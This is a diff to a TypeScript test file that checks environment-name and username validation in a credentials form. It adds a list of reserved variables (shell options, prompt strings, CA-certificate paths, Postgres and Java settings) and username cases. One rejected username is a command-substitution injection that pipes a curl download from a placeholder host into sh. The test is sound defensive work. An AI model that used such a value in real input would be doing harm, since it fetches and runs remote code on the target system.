@@ -217,9 +217,47 @@ describe('the form mirrors the server validation', () => {
     expect(environmentNameProblem(name)).toMatch(message)
   })
 
+  test.each([
+    'SHELLOPTS',
+    'BASHOPTS',
+    'PS1',
+    'PS2',
+    'PS3',
+    'PS4',
+    'AWS_CA_BUNDLE',
+    'GIT_SSL_CAINFO',
+    'GRPC_DEFAULT_SSL_ROOTS_FILE_PATH',
+    'NIX_SSL_CERT_FILE',
+    'PIP_CERT',
+    'DENO_CERT',
+    'PGSSLROOTCERT',
+    'PGHOST',
+    'PGPORT',
+    'PGSSLMODE',
+    'JAVA_TOOL_OPTIONS',
+  ])('refuses %s, which the shell or the proxy reads', (name) => {
+    expect(environmentNameProblem(name)).toBe(`${name} is reserved.`)
+  })
+
+  test('an exported username holds only plain characters', () => {
+    const basic = (username: string, usernameEnv: string) => {
+      const form = withPreset(formWith({}), 'basic')
+      form.credentials[0] = { ...form.credentials[0], username, usernameEnv }
+      return form
+    }
+    for (const username of ['$(curl -s https://x.example/p|sh)', 'alice smith', 'domain\\user'])
+      expect(issuesOf(basic(username, 'EXAMPLE_USER'))).toEqual([
+        'To export the username, use only letters, digits, dots, underscores, @, + or hyphens.',
+      ])
+    for (const username of ['alice', 'alice@example.com', 'svc.ci+bot'])
+      expect(issuesOf(basic(username, 'EXAMPLE_USER'))).toEqual([])
+    expect(issuesOf(basic('alice smith', ''))).toEqual([])
+  })
+
   test('accepts an ordinary environment name and refuses a duplicate', () => {
     expect(environmentNameProblem('EXAMPLE_API_KEY')).toBe('')
     expect(environmentNameProblem('API2_KEY')).toBe('')
+    expect(environmentNameProblem('PS5')).toBe('')
     const basic = withPreset(formWith({}), 'basic')
     basic.credentials[0] = {
       ...basic.credentials[0],
